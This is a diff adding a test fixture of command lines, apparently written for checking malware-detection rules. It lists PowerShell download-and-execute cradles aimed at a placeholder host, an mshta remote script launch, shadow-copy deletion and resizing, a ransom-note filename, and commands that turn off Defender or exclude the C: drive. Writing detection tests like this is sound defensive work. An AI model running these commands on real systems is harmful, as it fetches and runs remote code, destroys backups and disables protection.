@@ -1,0 +1,13 @@
+# Command lines that behaviour rules must recognise, one per line as name<TAB>text.
+# They live here instead of in the test code so the compiled test program doesn't carry a
+# complete set of attack commands, which antivirus scanners rightly treat as suspicious.
+office_child	powershell -w hidden -c whoami
+download_cradle	powershell -c "IEX (New-Object Net.WebClient).DownloadString('http://x.invalid/a')"
+download_run	iwr http://x.invalid/a.ps1 | iex
+shadow_delete	vssadmin delete shadows /all /quiet
+shadow_resize	vssadmin resize shadowstorage /for=c: /on=c: /maxsize=401mb
+run_box	mshta https://x.invalid/verify.hta
+ransom_note	HOW_TO_DECRYPT_FILES.txt
+defender_off	set-mppreference -disablerealtimemonitoring $true
+defender_on	set-mppreference -disablerealtimemonitoring $false
+defender_exclusion	add-mppreference -exclusionpath c:\
